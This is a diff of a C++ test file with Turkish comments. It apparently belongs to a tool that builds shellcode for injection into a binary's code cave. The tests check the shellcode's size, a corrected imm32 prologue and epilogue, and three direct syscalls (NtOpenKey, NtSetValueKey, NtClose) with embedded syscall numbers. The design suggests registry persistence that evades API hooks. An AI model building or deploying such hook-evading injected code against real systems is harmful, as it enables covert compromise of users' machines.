@@ -101,20 +101,20 @@ int main() {
         const auto& b = S.bytes;
         CHECK(b.size() > 128 && b.size() <= 0x400,
               "Mod4-kabuk: boyut tipik mağara boşluğu içinde");
-        // prologue: push rbx; push rbp; sub rsp,0xB8
-        CHECK(b[0] == 0x53 && b[1] == 0x55 && b[2] == 0x48 && b[3] == 0x83,
-              "Mod4-kabuk: prologue (parite + yerel alan)");
+        // prologue: push rbx; push rbp; sub rsp,0xB8 (imm32 formu — D11-a işaret tuzağı düzeltmesi)
+        CHECK(b[0] == 0x53 && b[1] == 0x55 && b[2] == 0x48 && b[3] == 0x81,
+              "Mod4-kabuk: prologue (parite + yerel alan, imm32)");
         // 3 syscall (NtOpenKey/NtSetValueKey/NtClose)
         int nSys = 0;
         for (size_t i = 0; i + 1 < b.size(); ++i)
             if (b[i] == 0x0F && b[i + 1] == 0x05) ++nSys;
         CHECK(nSys == 3, "Mod4-kabuk: tam 3 syscall (SSN'ler gömülü)");
-        // epilogue: add rsp,0xB8; pop rbp; pop rbx; ret — kod bölümünün sonunda
+        // epilogue: add rsp,0xB8(imm32); pop rbp; pop rbx; ret — kod bölümünün sonunda
         // (veri bölümü epilogue'den SONRA gelir — kabuk = kod + gömülü veri)
-        const uint8_t epi[7] = {0x48, 0x83, 0xC4, 0xB8, 0x5D, 0x5B, 0xC3};
+        const uint8_t epi[10] = {0x48, 0x81, 0xC4, 0xB8, 0x00, 0x00, 0x00, 0x5D, 0x5B, 0xC3};
         size_t epiPos = std::string::npos;
-        for (size_t i = 0; i + 7 <= b.size(); ++i)
-            if (std::memcmp(b.data() + i, epi, 7) == 0) { epiPos = i; break; }
+        for (size_t i = 0; i + 10 <= b.size(); ++i)
+            if (std::memcmp(b.data() + i, epi, 10) == 0) { epiPos = i; break; }
         CHECK(epiPos != std::string::npos,
               "Mod4-kabuk: epilogue (yığın paritesi + özgün dönüş)");
         // SSN'ler gerçekten gömülü mü: B8 25 00 00 00 / B8 17 01 00 00 / B8 19 00 00 00
